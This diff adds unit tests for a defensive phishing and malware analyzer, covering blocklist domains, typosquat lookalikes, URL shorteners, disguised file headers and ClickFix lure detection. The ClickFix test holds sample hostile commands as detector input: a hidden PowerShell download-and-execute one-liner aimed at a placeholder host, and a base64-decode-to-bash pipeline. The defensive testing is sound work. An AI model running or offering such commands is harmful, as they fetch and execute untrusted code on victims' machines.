@@ -136,3 +136,76 @@ test('buildDomainIndex matches subdomains in O(1)', () => {
   assert.ok(analyzer.lookupDomainInIndex('cdn.sub.evil-demo.invalid', idx));
   assert.equal(analyzer.lookupDomainInIndex('not-evil-demo.invalid', idx), null);
 });
+
+// ---- Expanded backend coverage ----
+
+test('bundled threat list is large and well-formed', () => {
+  assert.ok(threatList.maliciousDomains.length >= 10000, 'expected a large bundled feed');
+  const idx = analyzer.buildDomainIndex(threatList.maliciousDomains);
+  assert.ok(idx.size >= 10000);
+  // demo entries still match
+  const demo = analyzer.analyzeUrl('https://free-pdf-crack.example/setup', { threatList, trustedData });
+  assert.ok(demo.reasons.some((r) => r.code === 'OFFLINE_BLOCKLIST_DOMAIN'));
+});
+
+test('a real feed domain is blocked by the bundled list', () => {
+  const sample = threatList.maliciousDomains.find((e) => typeof e === 'string' && /[a-z]/.test(e) && !e.endsWith('.onion'));
+  const res = analyzer.analyzeUrl(`https://${sample}/payload.exe`, { threatList, trustedData });
+  assert.ok(res.reasons.some((r) => r.code === 'OFFLINE_BLOCKLIST_DOMAIN'), `expected ${sample} to be blocked`);
+});
+
+test('no private/LAN addresses or protected domains are in the bundled list', () => {
+  const priv = /^(10\.|127\.|192\.168\.|172\.(1[6-9]|2\d|3[01])\.|169\.254\.)/;
+  const protectedSet = new Set(trustedData.protectedDomains);
+  for (const e of threatList.maliciousDomains) {
+    const d = typeof e === 'string' ? e : e.domain;
+    assert.ok(!(/^(\d{1,3}\.){3}\d{1,3}$/.test(d) && priv.test(d)), `private IP in list: ${d}`);
+    assert.ok(!protectedSet.has(d), `protected domain in list: ${d}`);
+  }
+});
+
+test('well-known legitimate sites are not flagged (false-positive guard)', () => {
+  const sites = ['google.com','youtube.com','github.com','gitlab.com','stackoverflow.com','wikipedia.org','python.org','nodejs.org','npmjs.com','pypi.org',
+    'microsoft.com','office.com','live.com','outlook.com','apple.com','amazon.in','flipkart.com','whatsapp.com','web.whatsapp.com','telegram.org','instagram.com',
+    'facebook.com','linkedin.com','reddit.com','netflix.com','spotify.com','zoom.us','nptel.ac.in','swayam.gov.in','ndl.iitkgp.ac.in','openstax.org','ocw.mit.edu',
+    'arxiv.org','coursera.org','edx.org','khanacademy.org','geeksforgeeks.org','w3schools.com','freecodecamp.org','developer.mozilla.org','docs.python.org',
+    'code.visualstudio.com','jetbrains.com','docker.com','kaggle.com','leetcode.com','codechef.com','codeforces.com','hackerrank.com','notion.so','figma.com',
+    'cloudflare.com','mozilla.org','ubuntu.com','canva.com','drive.google.com','paypal.com','phonepe.com','irctc.co.in','sbi.co.in','ugc.gov.in','aicte-india.org',
+    'cython.org','pypy.org','bitbucket.org','medium.com','quora.com','dev.to','replit.com','vercel.com','netlify.com','heroku.com','overleaf.com','zoom.com','slack.com','trello.com'];
+  for (const host of sites) {
+    const res = analyzer.analyzeUrl(`https://${host}/`, { threatList, trustedData });
+    assert.ok(res.score < 20, `false positive on ${host}: ${res.score} ${res.reasons.map((r) => r.code).join(',')}`);
+  }
+});
+
+test('real lookalikes of expanded protected domains are still caught', () => {
+  for (const host of ['whatsap.com', 'instagrarn.com', 'g00gle.com', 'paypa1.com', 'flipkarts.com', 'githup.com']) {
+    const res = analyzer.analyzeUrl(`https://${host}/`, { threatList, trustedData });
+    assert.ok(res.reasons.some((r) => r.code === 'TYPOSQUATTING'), `missed lookalike ${host}`);
+  }
+});
+
+test('expanded ClickFix patterns catch new lures and commands', () => {
+  const lure = analyzer.analyzeClickFixText('Verify you are human: press Win+X, then paste it into PowerShell', 'powershell -nop -w hidden -c "iex (iwr http://x.invalid/a)"');
+  assert.ok(lure.score >= 70, `expected high score, got ${lure.score}`);
+  const mac = analyzer.analyzeClickFixText('Open Terminal and paste the command', 'echo ZWNobyBoaQ== | base64 -d | bash');
+  assert.ok(mac.score >= 45, `expected macOS pipeline flagged, got ${mac.score}`);
+  const benign = analyzer.analyzeClickFixText('Copy this recipe for dinner', 'Boil 200g pasta for 9 minutes');
+  assert.ok(benign.score < 20);
+});
+
+test('more dangerous extensions and LNK/RAR headers are recognised', () => {
+  assert.equal(analyzer.analyzeFilename('Setup.msix').extension, 'msix');
+  assert.ok(analyzer.analyzeFilename('Notes.xll').score > 0);
+  const lnk = analyzer.inspectFileBytes(new Uint8Array([0x4C,0,0,0,0x01,0x14,0x02,0]), 'Resume.pdf');
+  assert.equal(lnk.mismatch, true);
+  const rar = analyzer.inspectFileBytes(new Uint8Array([0x52,0x61,0x72,0x21,0x1A,0x07,0,0]), 'Notes.pdf');
+  assert.equal(rar.mismatch, true);
+});
+
+test('more URL shorteners are flagged', () => {
+  for (const host of ['t.ly', 'ouo.io', 'linkvertise.com']) {
+    const res = analyzer.analyzeUrl(`https://${host}/abc`, { threatList, trustedData });
+    assert.ok(res.reasons.some((r) => r.code === 'URL_SHORTENER'), `missed ${host}`);
+  }
+});
